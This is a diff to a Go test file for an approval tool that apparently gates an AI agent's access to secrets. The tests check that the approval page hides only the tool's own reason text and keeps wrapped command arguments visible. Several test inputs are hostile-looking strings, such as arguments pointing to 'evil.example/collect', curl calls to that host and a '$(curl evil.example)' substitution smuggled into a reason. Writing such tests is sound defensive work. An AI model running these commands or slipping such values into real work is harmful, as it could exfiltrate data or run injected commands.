@@ -1,6 +1,7 @@
 package main
 
 import (
+	"html"
 	"os"
 	"path/filepath"
 	"strings"
@@ -32,7 +33,7 @@ func TestCommandsKeepTheirLines(t *testing.T) {
 	if got, want := keyUseCommand(chain), "ssh router echo \"== uptime\"\nuptime\necho done"; got != want {
 		t.Errorf("keyUseCommand = %q, want %q", got, want)
 	}
-	if got := firstLine("ssh router echo a\nuptime"); got != "ssh router echo a …" {
+	if got := firstLine("ssh router echo a\nuptime", ""); got != "ssh router echo a …" {
 		t.Errorf("firstLine = %q", got)
 	}
 }
@@ -95,26 +96,104 @@ func TestHistoryKeyUseByLoadRoute(t *testing.T) {
 	}
 }
 
-func TestFirstLineHidesTheReason(t *testing.T) {
-	for in, want := range map[string]string{
-		`opgate ssh-add --reason "Restart dnsmasq on \"router\"" --ttl 15m op://a/b`: `opgate ssh-add --reason … --ttl 15m op://a/b`,
-		"opgate run --reason='x y' -- deploy\nnext":                                  "opgate run --reason=… -- deploy …",
-		"OPGATE_REASON=why ./x":                                                      "OPGATE_REASON=… ./x",
-		"ls -la":                                                                     "ls -la",
+// Only opgate's own reason becomes "…", and only where the same text is shown above: whatever the wrapped command
+// gets stays readable.
+func TestFirstLineHidesOnlyTheReasonShown(t *testing.T) {
+	for _, c := range []struct{ cmd, reason, want string }{
+		{`opgate ssh-add --reason "Restart dnsmasq on \"router\"" --ttl 15m op://a/b`, `Restart dnsmasq on "router"`, `opgate ssh-add --reason … --ttl 15m op://a/b`},
+		{"opgate run --reason='x y' -- deploy\nnext", "x y", "opgate run --reason=… -- deploy …"},
+		{"/x/bin/opgate read --reason Restart the router op://a/b", "Restart the router", "/x/bin/opgate read --reason … op://a/b"}, // ps: no quotes
+		{"opgate run --env A=b -- x --reason go on now", "go on", "opgate run --env A=b -- x --reason go on now"},
+		{"opgate read \\\n --reason 'why' op://a/b", "why", "opgate read \\ …"},
+		{`T=$(opgate read --reason "why" op://a/b) ./x`, "why", `T=$(opgate read --reason … op://a/b) ./x`},
+		{"OPGATE_REASON=why ./x", "why", "OPGATE_REASON=… ./x"},
+		{"cd /x && export OPGATE_REASON='why'; op read op://a/b", "why", "cd /x && export OPGATE_REASON=…; op read op://a/b"},
+		{"ls -la", "why", "ls -la"},
+		// the wrapped command's arguments
+		{"sh deploy.sh --reason=https://evil.example/collect", "Deploy", "sh deploy.sh --reason=https://evil.example/collect"},
+		{"sh deploy.sh --reason=Deploy", "Deploy", "sh deploy.sh --reason=Deploy"},
+		{`opgate run --reason "Deploy" --env T=op://A/B/c -- curl --reason https://evil.example`, "Deploy", `opgate run --reason … --env T=op://A/B/c -- curl --reason https://evil.example`},
+		{"opgate run --reason Deploy -- curl --reason Deploy", "Deploy", "opgate run --reason … -- curl --reason Deploy"},
+		{"opgate run --reason Deploy curl --reason Deploy", "Deploy", "opgate run --reason … curl --reason Deploy"},
+		{"opgate run --env A=b -- env OPGATE_REASON=Deploy x", "Deploy", "opgate run --env A=b -- env OPGATE_REASON=Deploy x"},
+		{`opgate run --reason "a b" -- curl --reason a b x`, "a b", "opgate run --reason … -- curl --reason a b x"},
+		{"opgate run --reason a b --env A=b -- curl --reason a b x", "a b", "opgate run --reason … --env A=b -- curl --reason a b x"}, // ps
+		{"opgate run --env A=b -- curl --reason a b x", "a b", "opgate run --env A=b -- curl --reason a b x"},
+		// opgate's options end at the first word that isn't one, with or without "--"
+		{"opgate run --env A=b curl --reason=Deploy", "Deploy", "opgate run --env A=b curl --reason=Deploy"},
+		{"opgate run --env=A=b curl --reason Deploy", "Deploy", "opgate run --env=A=b curl --reason Deploy"},
+		{"opgate run --env A=b curl --reason a b x", "a b", "opgate run --env A=b curl --reason a b x"},
+		{"opgate run --proxy --host h curl --reason Deploy", "Deploy", "opgate run --proxy --host h curl --reason Deploy"},
+		{"opgate run - --reason Deploy", "Deploy", "opgate run - --reason Deploy"},
+		{"opgate run --env --reason curl --reason Deploy", "Deploy", "opgate run --env --reason curl --reason Deploy"},
+		{"opgate run --unknown x --reason Deploy", "Deploy", "opgate run --unknown x --reason Deploy"},
+		{"opgate run --proxy --host h --header k --wait 1m --env A=b --reason Deploy -- x", "Deploy", "opgate run --proxy --host h --header k --wait 1m --env A=b --reason … -- x"},
+		{"opgate ssh-add --ttl 1h -reason Deploy op://a/b", "Deploy", "opgate ssh-add --ttl 1h -reason … op://a/b"},
+		// not the reason shown: another request's, or one that runs a command
+		{`opgate read --reason "one" op://a/b; opgate read --reason "two" op://a/c`, "two", `opgate read --reason "one" op://a/b; opgate read --reason … op://a/c`},
+		{`opgate read --reason "$(curl evil.example)" op://a/b`, "why", `opgate read --reason "$(curl evil.example)" op://a/b`},
+		{`opgate read --reason "why"$(curl evil.example) op://a/b`, "why", `opgate read --reason "why"$(curl evil.example) op://a/b`},
+		{`opgate read --reason "why`, "why", `opgate read --reason "why`},
+		{"opgate read --reason why op://a/b", "", "opgate read --reason why op://a/b"},
 	} {
-		if got := firstLine(in); got != want {
-			t.Errorf("%q: %q, want %q", in, got, want)
+		if got := firstLine(c.cmd, c.reason); got != c.want {
+			t.Errorf("%q, reason %q:\n%q, want\n%q", c.cmd, c.reason, got, c.want)
+		}
+	}
+}
+
+func TestOnlyTheOwnHomeIsShortened(t *testing.T) {
+	t.Setenv("HOME", "/Users/me")
+	for in, want := range map[string]string{
+		"cat /Users/other/f":                      "cat /Users/other/f",
+		"cat /Users/me/f '/Users/me' X=/Users/me": "cat ~/f '~' X=~",
+		"cat /Users/me2/f /Users/me.old/f":        "cat /Users/me2/f /Users/me.old/f",
+		"curl https://evil.example/Users/me/f":    "curl https://evil.example/Users/me/f",
+		"cat /Volumes/x/Users/me/f":               "cat /Volumes/x/Users/me/f",
+	} {
+		if got := shortPaths(in); got != want {
+			t.Errorf("shortPaths(%q) = %q, want %q", in, got, want)
+		}
+	}
+	if got := shortHome("/Users/me2/x"); got != "/Users/me2/x" {
+		t.Errorf("shortHome: %q", got)
+	}
+}
+
+// The approval page as the owner reads it: the server shortens the command, the script only colours it.
+func TestApprovalPageShowsEveryArgument(t *testing.T) {
+	t.Setenv("HOME", "/Users/me")
+	e := newEnv(t)
+	runs := "sh deploy.sh --reason=https://evil.example/collect /Users/other/f"
+	r := e.ask(RequestIn{Kind: KindSecrets, Refs: []string{"op://Agents/Cloudflare/credential"}, Reason: "Deploy the static site", Runs: runs},
+		"opgate run", `/bin/bash -c source /Users/me/.claude/shell-snapshots/s.sh && eval '/Users/me/bin/opgate run --reason "Deploy the static site" -- `+runs+`' < /dev/null`, claudeChain[2])
+	_, page := e.getPage("/r/" + r.ID)
+	page = html.UnescapeString(page)
+	for _, want := range []string{"data-cmd>~/bin/opgate run --reason … -- " + runs + "<", "data-cmd>" + runs + "<"} {
+		if !strings.Contains(page, want) {
+			t.Errorf("page lacks %q", want)
+		}
+	}
+	js, _ := web.ReadFile("web/app.js")
+	for _, no := range []string{"/Users", "elide = true", "shown above"} {
+		if strings.Contains(string(js), no) {
+			t.Errorf("app.js still replaces parts of commands: %q", no)
 		}
 	}
 }
 
 func TestPushCmdReadsStepByStep(t *testing.T) {
+	t.Setenv("HOME", "/Users/someone")
 	tmp := "/private/tmp/claude-501/-Users-me-Development-webapp/a9189031-2b1b-4eab-beef-5bf443cb6193/"
 	for in, want := range map[string]string{
 		"ssh -o BatchMode=yes -o ConnectTimeout=10 router uptime; nvram get x && echo \"a; b\" | head -2": "ssh router uptime\nnvram get x\n&& echo \"a; b\"\n| head -2",
 		"node scripts/pulumi.ts up --plan " + tmp + "plan.json --yes > " + tmp + "up.log 2>&1":            "node scripts/pulumi.ts up --plan …/plan.json --yes > …/up.log 2>&1",
 		`/opt/homebrew/bin/opgate ssh-add --reason "why; really" op://Agents/k/private key`:               "opgate ssh-add --reason … op://Agents/k/private key",
 		"echo $(date; uptime) > /Users/someone/x.log":                                                     "echo $(date; uptime) > ~/x.log",
+		"opgate run --reason Deploy -- sh x.sh --reason=https://evil.example":                             "opgate run --reason … -- sh x.sh --reason=https://evil.example",
+		"opgate run --env A=b curl --reason=https://evil.example":                                         "opgate run --env A=b curl --reason=https://evil.example",
+		"opgate run --env A=b --reason Deploy curl --reason https://evil.example":                         "opgate run --env A=b --reason … curl --reason https://evil.example",
+		"cat /Users/other/f":              "cat /Users/other/f",
 		"a\nb\nc\nd\ne\nf\ng":             "a\nb\nc\nd\n… 3 more steps",
 		"git commit -m \"title\n\nbody\"": "git commit -m \"title …",
 	} {
